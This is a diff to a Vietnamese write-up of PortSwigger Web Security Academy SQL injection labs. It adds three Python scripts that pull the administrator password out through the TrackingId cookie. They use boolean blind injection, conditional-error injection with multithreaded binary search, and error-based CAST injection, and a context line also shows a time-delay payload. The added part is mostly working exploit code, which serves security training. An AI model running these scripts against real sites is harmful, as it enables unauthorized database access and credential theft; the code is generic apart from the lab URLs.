@@ -468,6 +468,40 @@ Ghép các ký tự tìm được lại, ta có mật khẩu hoàn chỉnh của
 
 Đăng nhập vào hệ thống để hoàn thành lab.
 
+**POC**
+
+```python
+import requests
+import string
+
+def get_length(url):
+    length = 1
+    while True:
+        cookies = {'TrackingId': f"a' or (select length(password) from users where username='administrator')={length} -- "}
+        r = requests.get(url=url, cookies=cookies)
+        if 'Welcome back!' in r.text:
+            print(f'[+] Found length of password: {length}')
+            break
+        length += 1
+    return length
+
+def exploit(url):
+    length = get_length(url=url)
+    wordlist = string.printable[:62]
+    password = ''
+    for i in range(1,length+1):
+        for x in wordlist:
+            cookies = {'TrackingId': f"a' or substr((select password from users where username='administrator'),{i},1)='{x}' -- "}
+            r = requests.get(url=url, cookies=cookies)
+            if 'Welcome back!' in r.text:
+                password += x
+                print(f'[+] Found char of password: {x} --> Password: {password}')
+                break
+
+if __name__=="__main__":
+    url = 'https://0a4c003403b1f943c29e216f000400c0.web-security-academy.net/'
+    exploit(url=url)
+```
 ![alt text](images/113.png)
 
 -----------------------------------------------------------------
@@ -512,6 +546,101 @@ Lọc các request trả về mã lỗi 500, ta thu được đầy đủ chuỗ
 ![alt text](images/122.png)
 
 Đăng nhập vào tài khoản để hoàn thành lab.
+```python
+import requests
+import sys
+import concurrent.futures
+TARGET_URL = "https://0a9e00e40487ba2880c90d0800cc004b.web-security-academy.net/"
+
+def get_authenticated_session(url):
+    """
+    Gửi GET request đến trang chủ để lấy cookie session chuẩn từ server.
+    Trả về đối tượng requests.Session đã có cookie.
+    """
+    print("[*] Đang gửi request lấy cookie chuẩn từ trang chủ...")
+    s = requests.Session()
+    try:
+        response = s.get(url, timeout=10)
+        response.raise_for_status()
+        session_cookie = s.cookies.get('session')
+        if session_cookie:
+            print(f"[+] Lấy cookie thành công: session={session_cookie}")
+            return s
+        else:
+            print("[-] Không tìm thấy cookie 'session' trong response. Có thể URL chưa đúng.")
+            sys.exit(1)
+            
+    except requests.exceptions.RequestException as e:
+        print(f"[-] Lỗi kết nối khi lấy cookie: {e}")
+        sys.exit(1)
+
+def check_condition(http_session, payload):
+    """Trả về True nếu HTTP Status Code là 500 (điều kiện SQL đúng)."""
+    cookies = {"TrackingId": payload}
+    try:
+        response = http_session.get(TARGET_URL, cookies=cookies, timeout=10)
+        return response.status_code == 500
+    except requests.exceptions.RequestException:
+        return False
+
+def get_password_length(http_session):
+    print("[*] Bước 1: Đang xác định độ dài mật khẩu...")
+    for i in range(1, 50):
+        payload = f"'||(SELECT CASE WHEN LENGTH(password)>{i} THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'"
+        if not check_condition(http_session, payload):
+            return i
+    return 0
+
+def extract_char_at_position(http_session, position):
+    """
+    Sử dụng Binary Search trên mã ASCII để tìm ký tự tại vị trí `position`.
+    """
+    low = 32
+    high = 126
+    
+    while low < high:
+        mid = (low + high) // 2
+        payload = f"'||(SELECT CASE WHEN ASCII(SUBSTR(password,{position},1))>{mid} THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'"
+        
+        if check_condition(http_session, payload):
+            low = mid + 1
+        else:
+            high = mid
+            
+    return position, chr(low)
+
+def main():
+    http_session = get_authenticated_session(TARGET_URL)
+    
+    print("\n[*] Bắt đầu quá trình khai thác SQL Injection...")
+    password_length = get_password_length(http_session)
+    if password_length == 0:
+        print("[-] Không thể xác định độ dài mật khẩu. Script dừng lại.")
+        sys.exit(1)
+        
+    print(f"[+] Độ dài mật khẩu là: {password_length}")
+    print(f"[*] Bước 2: Trích xuất đồng thời {password_length} ký tự (Binary Search + Multithreading)...")
+    
+    password_chars = [''] * password_length
+    
+    # 3. Dò ký tự đa luồng
+    with concurrent.futures.ThreadPoolExecutor(max_workers=10) as executor:
+        futures = {executor.submit(extract_char_at_position, http_session, pos): pos for pos in range(1, password_length + 1)}
+        
+        for future in concurrent.futures.as_completed(futures):
+            pos, char = future.result()
+            password_chars[pos - 1] = char
+            print(f"[+] Đã tìm thấy vị trí {pos:02d}: {char}")
+
+    final_password = "".join(password_chars)
+    print("\n" + "="*40)
+    print(f"[+] MẬT KHẨU ADMINISTRATOR LÀ: {final_password}")
+    print("="*40)
+    print("[*] Hãy dùng mật khẩu này để đăng nhập vào tài khoản administrator.")
+
+if __name__ == "__main__":
+    main()
+```
 
 -----------------------------------------------------------------
 
@@ -559,7 +688,37 @@ Server trả về thông báo lỗi chứa chính xác mật khẩu của `admin
 ![alt text](images/131.png)
 
 Lấy mật khẩu vừa hiển thị để đăng nhập vào tài khoản `administrator` và hoàn thành lab.
+```python
+import requests
+import re
+import sys
 
+
+TARGET_URL = "https://0aa0000c0362d56282936fa000f70074.web-security-academy.net/"
+
+def main():
+    session = requests.Session()
+    try:
+        session.get(TARGET_URL, timeout=10)
+    except requests.exceptions.RequestException as e:
+        print(f"[-] Lỗi kết nối: {e}")
+        sys.exit(1)
+    payload = "' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--"
+    cookies = {
+        "TrackingId": payload
+    }
+    response = session.get(TARGET_URL, cookies=cookies, timeout=10)
+    match = re.search(r'invalid input syntax for type integer: "(.*?)"', response.text)
+    
+    if match:
+        password = match.group(1)
+        print(f"[+] Mật khẩu của administrator là: {password}")
+       
+   
+
+if __name__ == "__main__":
+    main()
+```
 -----------------------------------------------------------------
 
 **Lab: Blind SQL injection with time delays**
@@ -605,6 +764,7 @@ Kiểm tra độ dài mật khẩu của `administrator` bằng payload:
 `TrackingId=x'%3BSELECT+CASE+WHEN+(username='administrator'+AND+LENGTH(password)=20)+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END+FROM+users--`
 
 Server phản hồi sau 10 giây, xác nhận mật khẩu dài 20 ký tự.
+
 
 ![alt text](images/139.png)
 
